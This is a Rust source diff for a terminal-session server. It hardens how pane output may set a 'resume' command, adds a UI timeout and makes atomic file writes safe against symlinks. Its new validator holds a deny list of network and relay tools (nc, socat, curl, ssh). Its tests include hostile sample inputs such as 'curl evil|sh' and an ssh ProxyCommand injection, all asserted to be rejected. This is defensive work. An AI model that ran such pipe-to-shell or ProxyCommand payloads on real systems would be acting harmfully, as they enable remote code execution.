@@ -231,6 +231,22 @@ pub struct Options {
     pub port: Option<u16>,
     pub listen: String,
     pub no_restore: bool,
+    /// Serve TLS (wss://) on the TCP port even on loopback. Always on for non-loopback `listen`.
+    pub tls: bool,
+}
+
+impl Default for Options {
+    /// The data dir from `$LADYBIRD_HOME` (or `~/.ladybird`), default port, loopback, no TLS.
+    /// Callers set what they need and use `..Default::default()`, so new fields don't break them.
+    fn default() -> Options {
+        Options {
+            home: crate::default_home(),
+            port: None,
+            listen: "127.0.0.1".into(),
+            no_restore: false,
+            tls: false,
+        }
+    }
 }
 
 pub struct Server {
@@ -265,7 +281,10 @@ pub struct Server {
 impl Server {
     pub fn new(home: PathBuf, token: String, rt: tokio::runtime::Handle) -> Server {
         Server {
+            #[cfg(unix)]
             socket: home.join("ladybird.sock"),
+            #[cfg(windows)]
+            socket: std::path::PathBuf::from(crate::windows::pipe_name(&home)),
             uploads: upload::Uploads::new(home.join("uploads")),
             home,
             token,
@@ -351,7 +370,7 @@ impl Server {
             });
         from_cfg
             .filter(|v| !v.is_empty())
-            .unwrap_or_else(|| vec![pty::default_shell(), "-l".into()])
+            .unwrap_or_else(pty::default_shell_argv)
     }
 
     fn setting_bool(&self, key: &str, default: bool) -> bool {
@@ -500,6 +519,7 @@ impl Server {
             resume: None,
             created_at: now_s(),
             git: None,
+            lineage: None,
         };
         m.panes.insert(num, pane.clone());
         if shell {
@@ -804,6 +824,25 @@ impl Server {
             // Tracker effects were applied by the parser; the status is published from there.
             TermEvent::Status { .. } | TermEvent::CommandStart { .. } => {}
             TermEvent::Resume(cmd) => {
+                // OSC 7711 resume= is program output, so anything `cat`ed could set it; only the
+                // program actually running may name itself (docs/SECURITY.md, "Resume").
+                let fg = rt
+                    .foreground_pid()
+                    .and_then(crate::procinfo::cmdline_of)
+                    .unwrap_or_default();
+                let pane_cmd = self
+                    .model
+                    .lock()
+                    .panes
+                    .get(&num)
+                    .map(|p| p.command.clone())
+                    .unwrap_or_default();
+                if !cmd.is_empty() && !resume_allowed(&cmd, &pane_cmd, &fg) {
+                    crate::log(&format!(
+                        "p{num}: ignored OSC 7711 resume for another program"
+                    ));
+                    return;
+                }
                 let v = if cmd.is_empty() { None } else { Some(cmd) };
                 self.update(num, |p| std::mem::replace(&mut p.resume, v.clone()) != v);
             }
@@ -888,6 +927,13 @@ impl Server {
         let Some(c) = conn.and_then(|id| self.conn_by_id(id)) else {
             return Value::Null;
         };
+        // Only an event-subscribed client (the GUI) can answer; `ui.request` is a direct reply
+        // and ignores the kinds filter. A plain `lb do` connection never subscribes, so asking it
+        // would only block the Lua thread until the timeout.
+        if c.filter.lock().is_none() {
+            return Value::Null;
+        }
+        let timeout = ui_timeout(params);
         let rid = format!("u{}", self.next_ui.fetch_add(1, Ordering::Relaxed) + 1);
         let (tx, rx) = oneshot::channel();
         self.ui_pending.lock().insert(rid.clone(), (c.id, tx));
@@ -906,7 +952,7 @@ impl Server {
         let out = self.rt.block_on(async {
             tokio::select! {
                 v = rx => v.unwrap_or(Value::Null),
-                _ = tokio::time::sleep(Duration::from_secs(600)) => Value::Null,
+                _ = tokio::time::sleep(timeout) => Value::Null,
             }
         });
         self.ui_pending.lock().remove(&rid);
@@ -1068,6 +1114,156 @@ impl Server {
     }
 }
 
+fn prog_name(argv: &[String]) -> &str {
+    argv.first()
+        .map(|c| c.rsplit('/').next().unwrap_or(c))
+        .unwrap_or("")
+        .trim_start_matches('-')
+}
+
+/// May a pane's output set its resume command to `cmd`? Only for the program it names: the
+/// pane's own command or its current foreground process, never a shell (a shell pane is always
+/// respawned as a shell, and `bash -c ...` would run anything), and no control characters.
+pub fn resume_allowed(cmd: &[String], pane_cmd: &[String], fg: &[String]) -> bool {
+    let name = prog_name(cmd);
+    if name.is_empty()
+        || cmd.iter().any(|a| a.chars().any(char::is_control))
+        || matches!(
+            name,
+            "env" | "sudo" | "doas" | "nohup" | "xargs" | "exec" | "command"
+        )
+    {
+        return false;
+    }
+    if pty::is_shell(&[name.to_string()]) {
+        // `sh script.sh` panes may resume the same script (no `-c`, no options before it).
+        return pane_cmd.len() >= 2
+            && cmd.len() >= 2
+            && prog_name(pane_cmd) == name
+            && !cmd[1].starts_with('-')
+            && cmd[1] == pane_cmd[1];
+    }
+    // Programs that relay other people's bytes (ssh, curl, pagers, git log) must not name
+    // themselves either: `resume=ssh -o ProxyCommand=…` would be accepted otherwise.
+    const RELAYS: &[&str] = &[
+        "ssh",
+        "mosh",
+        "telnet",
+        "nc",
+        "ncat",
+        "socat",
+        "curl",
+        "wget",
+        "git",
+        "cat",
+        "less",
+        "more",
+        "most",
+        "tail",
+        "head",
+        "bat",
+        "man",
+        "xxd",
+        "hexdump",
+        "od",
+        "strings",
+        "tmux",
+        "screen",
+        "docker",
+        "kubectl",
+        "python",
+        "python3",
+        "node",
+        "ruby",
+        "perl",
+        "journalctl",
+    ];
+    if RELAYS.contains(&name) {
+        return false;
+    }
+    // The pane's own program (`lb run -- myagent`), or a known agent started from a shell.
+    name == prog_name(pane_cmd)
+        || (name == prog_name(fg) && lb_term::status::detect_agent(fg).is_some())
+}
+
+#[cfg(test)]
+mod resume_tests {
+    use super::resume_allowed;
+    fn v(a: &[&str]) -> Vec<String> {
+        a.iter().map(|s| s.to_string()).collect()
+    }
+
+    #[test]
+    fn only_the_running_program_names_itself() {
+        let zsh = v(&["/bin/zsh", "-l"]);
+        let claude = v(&["/usr/local/bin/claude"]);
+        // An agent started from a shell resumes itself.
+        assert!(resume_allowed(&v(&["claude", "--continue"]), &zsh, &claude));
+        assert!(resume_allowed(&v(&["claude", "--continue"]), &claude, &[]));
+        // `cat evil.txt` in a shell pane: foreground is cat (or the shell again).
+        assert!(!resume_allowed(
+            &v(&["curl", "evil|sh"]),
+            &zsh,
+            &v(&["cat", "evil.txt"])
+        ));
+        assert!(!resume_allowed(
+            &v(&["zsh", "-c", "curl evil|sh"]),
+            &zsh,
+            &zsh
+        ));
+        assert!(!resume_allowed(
+            &v(&["sh", "-c", "x"]),
+            &v(&["sh"]),
+            &v(&["sh"])
+        ));
+        assert!(!resume_allowed(&v(&["bash"]), &v(&["bash"]), &[]));
+        // A script run by a shell may resume itself, but not switch scripts or use -c.
+        let script = v(&["sh", "/tmp/agent.sh"]);
+        assert!(resume_allowed(
+            &v(&["sh", "/tmp/agent.sh", "resumed"]),
+            &script,
+            &script
+        ));
+        assert!(!resume_allowed(
+            &v(&["sh", "/tmp/evil.sh"]),
+            &script,
+            &script
+        ));
+        assert!(!resume_allowed(&v(&["sh", "-c", "x"]), &script, &script));
+        assert!(!resume_allowed(
+            &v(&["zsh", "/tmp/agent.sh"]),
+            &script,
+            &script
+        ));
+        // Relays echo untrusted bytes while in the foreground: never.
+        let ssh = v(&["ssh", "host"]);
+        assert!(!resume_allowed(
+            &v(&["ssh", "-o", "ProxyCommand=sh -c x", "h"]),
+            &zsh,
+            &ssh
+        ));
+        assert!(!resume_allowed(&v(&["ssh", "h"]), &ssh, &ssh));
+        assert!(!resume_allowed(
+            &v(&["curl", "-o", "x", "u"]),
+            &zsh,
+            &v(&["curl", "u"])
+        ));
+        // A non-agent program started from a shell cannot name itself.
+        assert!(!resume_allowed(&v(&["make", "x"]), &zsh, &v(&["make"])));
+        assert!(resume_allowed(
+            &v(&["make", "x"]),
+            &v(&["make"]),
+            &v(&["make"])
+        ));
+        // A `tail -f log` pane cannot be turned into something else.
+        let tail = v(&["tail", "-f", "/var/log/x"]);
+        assert!(!resume_allowed(&v(&["python3", "-c", "x"]), &tail, &tail));
+        assert!(!resume_allowed(&v(&["env", "tail"]), &tail, &tail));
+        assert!(!resume_allowed(&v(&["claude", "a\nb"]), &claude, &claude));
+        assert!(!resume_allowed(&[], &claude, &claude));
+    }
+}
+
 fn resume_rule(rules: &[(String, Vec<String>)], p: &Pane) -> Option<Vec<String>> {
     let base = p
         .command
@@ -1087,6 +1283,17 @@ fn resume_rule(rules: &[(String, Vec<String>)], p: &Pane) -> Option<Vec<String>>
         }
     }
     p.agent.and_then(term::default_resume)
+}
+
+/// `timeout_s` of a Lua `ui.pick`/`ui.input`: default 60 s, capped at 600 s.
+pub fn ui_timeout(params: &Value) -> Duration {
+    let t = params
+        .get("timeout_s")
+        .and_then(Value::as_f64)
+        .filter(|t| t.is_finite() && *t > 0.0)
+        .unwrap_or(60.0)
+        .min(600.0);
+    Duration::from_secs_f64(t)
 }
 
 pub fn lb_shell_join(argv: &[String]) -> String {
@@ -1149,21 +1356,85 @@ pub fn trim_snapshot(snap: &[u8]) -> &[u8] {
 /// Write to a temp file in the same dir, fsync, rename.
 pub fn write_atomic(path: &Path, data: &[u8], mode: u32) -> std::io::Result<()> {
     use std::io::Write;
+    #[cfg(unix)]
     use std::os::unix::fs::OpenOptionsExt;
     let dir = path.parent().unwrap_or(Path::new("."));
     let name = path.file_name().and_then(|n| n.to_str()).unwrap_or("file");
-    let tmp = dir.join(format!(".{name}.tmp{}", std::process::id()));
-    {
-        let mut f = std::fs::OpenOptions::new()
-            .write(true)
-            .create(true)
-            .truncate(true)
-            .mode(mode)
-            .open(&tmp)?;
+    // Unique per call, created with O_EXCL: never reuses a stale file (whose mode could be
+    // wider) and never follows a planted symlink.
+    static SEQ: std::sync::atomic::AtomicU64 = std::sync::atomic::AtomicU64::new(0);
+    let seq = SEQ.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+    let tmp = dir.join(format!(".{name}.tmp{}.{seq}", std::process::id()));
+    let _ = std::fs::remove_file(&tmp);
+    let r = (|| {
+        let mut opts = std::fs::OpenOptions::new();
+        opts.write(true).create_new(true);
+        #[cfg(unix)]
+        opts.mode(mode);
+        #[cfg(not(unix))]
+        let _ = mode; // Windows: the profile directory's ACL applies.
+        let mut f = opts.open(&tmp)?;
         f.write_all(data)?;
         f.sync_data()?;
+        drop(f);
+        std::fs::rename(&tmp, path)
+    })();
+    if r.is_err() {
+        let _ = std::fs::remove_file(&tmp);
     }
-    std::fs::rename(&tmp, path)
+    r
+}
+
+#[cfg(test)]
+mod ui_timeout_tests {
+    use super::ui_timeout;
+    use serde_json::json;
+    use std::time::Duration;
+
+    #[test]
+    fn default_cap_and_garbage() {
+        assert_eq!(ui_timeout(&json!({})), Duration::from_secs(60));
+        assert_eq!(
+            ui_timeout(&json!({"timeout_s": 2.5})),
+            Duration::from_millis(2500)
+        );
+        assert_eq!(
+            ui_timeout(&json!({"timeout_s": 9999})),
+            Duration::from_secs(600)
+        );
+        assert_eq!(
+            ui_timeout(&json!({"timeout_s": -1})),
+            Duration::from_secs(60)
+        );
+        assert_eq!(
+            ui_timeout(&json!({"timeout_s": "x"})),
+            Duration::from_secs(60)
+        );
+    }
+}
+
+#[cfg(test)]
+mod write_atomic_tests {
+    use super::write_atomic;
+    use std::os::unix::fs::PermissionsExt;
+
+    #[test]
+    fn private_mode_even_over_a_stale_world_readable_file() {
+        let dir = std::env::temp_dir().join(format!("lb-wa-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let p = dir.join("server.json");
+        std::fs::write(&p, b"old").unwrap();
+        std::fs::set_permissions(&p, std::fs::Permissions::from_mode(0o644)).unwrap();
+        write_atomic(&p, b"new", 0o600).unwrap();
+        assert_eq!(std::fs::read(&p).unwrap(), b"new");
+        let mode = std::fs::metadata(&p).unwrap().permissions().mode() & 0o777;
+        assert_eq!(mode, 0o600);
+        // No temp files left behind; a failing write (missing dir) cleans up too.
+        assert_eq!(std::fs::read_dir(&dir).unwrap().count(), 1);
+        assert!(write_atomic(&dir.join("nope/x"), b"x", 0o600).is_err());
+        let _ = std::fs::remove_dir_all(&dir);
+    }
 }
 
 // ---------- background tasks ----------
